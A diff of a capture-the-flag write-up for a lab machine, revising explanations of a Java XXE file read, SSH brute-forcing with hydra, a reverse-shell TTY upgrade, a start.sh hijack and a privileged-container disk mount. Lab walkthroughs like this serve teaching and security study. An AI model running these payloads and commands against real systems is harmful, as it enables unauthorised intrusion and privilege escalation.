@@ -12,7 +12,7 @@ The machine's IP changes along the text because I had to restart the room a few 
 |---|---|
 | Web → `cave` | XXE and insecure deserialization in Java |
 | `cave` → `door` | Predictable password, generated from a regex |
-| `door` → `skeleton` | Private key exposed over HTTP, with its password in a `.txt` |
+| `door` → `skeleton` | Private key exposed over HTTP, with its password in a `.txt`, and the item from `oldman.gpg` in the `INVENTORY` variable |
 | `skeleton` → container root | `start.sh` runs as root but belongs to `skeleton` |
 | Container → host disk | Privileged container |
 
@@ -125,7 +125,7 @@ nc TARGET_IP 3333
 
 ![walk, attack and lamp on port 3333](../images/07-netcat-comandos.png)
 
-`lamp` returns a list of files, and one of them is `RPG.java`. The XXE lets us read its source:
+`lamp` returns a list of files, and one of them is `RPG.java`. The XXE lets us read its source. The list doesn't show the folder, but the file is in `/home/cave/src`, the same path that shows up later in the `ps` output in section 10:
 
 ```xml
 <?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:////home/cave/src/RPG.java'>]><root>&test;</root>
@@ -211,15 +211,15 @@ That gave a list of 1296 passwords, small enough to try against SSH on port 2222
 hydra -l door -P passwords.txt TARGET_IP ssh -s 2222 -t 60 -I
 ```
 
-![door's password found by hydra](../images/16-hydra.png)
+![door's password found by hydra](../images/15-hydra.png)
 
-To use `su` in the reverse shell, I first needed a real terminal:
+This password already allowed logging in over SSH, which is the more stable route and the one I ended up using later. Here I stayed in the reverse shell I had open and switched users with `su`. For that, I first needed a real terminal:
 
 ```bash
 python -c 'import pty;pty.spawn("/bin/bash")'
 ```
 
-![Shell with a TTY](../images/15-tty.png)
+![Shell with a TTY](../images/16-tty.png)
 ![Switching to door](../images/17-su-door.png)
 
 ## 6. The password hidden in info.txt
@@ -464,7 +464,17 @@ skeleton@cave:/opt/link$ sudo /bin/kill -9 $(pgrep -o -f "su - cave")
 Connection to cave.thm closed by remote host.
 ```
 
-The connection dropped, the container restarted, and the shell reached Kali:
+The connection dropped immediately. That needs an explanation, because the original script still has a `/bin/bash` after `su`. PID 1 was attached to a terminal (`pts/0`), so that bash should have opened and kept the container up.
+
+What changed was my edit. Bash doesn't load the whole script into memory: it reads it bit by bit and keeps track of where it stopped. While it was waiting on `su`, I wrote over the same file, which went from 107 to 165 bytes. When `su` died, bash went back to its old position, which now fell in the middle of the reverse shell line. From there on the quotes no longer match, and the script ends with a syntax error before reaching `/bin/bash`:
+
+```text
+start.sh: line 7: unexpected EOF while looking for matching `"'
+```
+
+That error comes from a local reproduction with the same files. Without the edit, the same test stops at `/bin/bash` and stays alive, and that bash would have to be killed too.
+
+With PID 1 gone, the container stopped, restarted and read the new `start.sh` from the beginning. The shell reached Kali:
 
 ```console
 $ nc -lvnp 4444
@@ -516,7 +526,7 @@ snap
 
 The host is called `outside`. The last flag is in `/mnt/host/root/info.txt`: `[REDACTED]`.
 
-This gives me root access to the host's disk, but I didn't open a shell on it. termack's writeup gets a shell another way, abusing the cgroups `release_agent`.
+This gives me root access to the host's disk, but not a shell on the host. Running `chroot /mnt/host /bin/bash` would swap my process's root for the host's, and I'd be using its files and programs. Even so, the process would stay in the container's namespaces, with the container's processes and network. A shell on the host needs a process created on the outside. termack's writeup gets a shell another way, abusing the cgroups `release_agent`.
 
 ## 12. Fixes
 
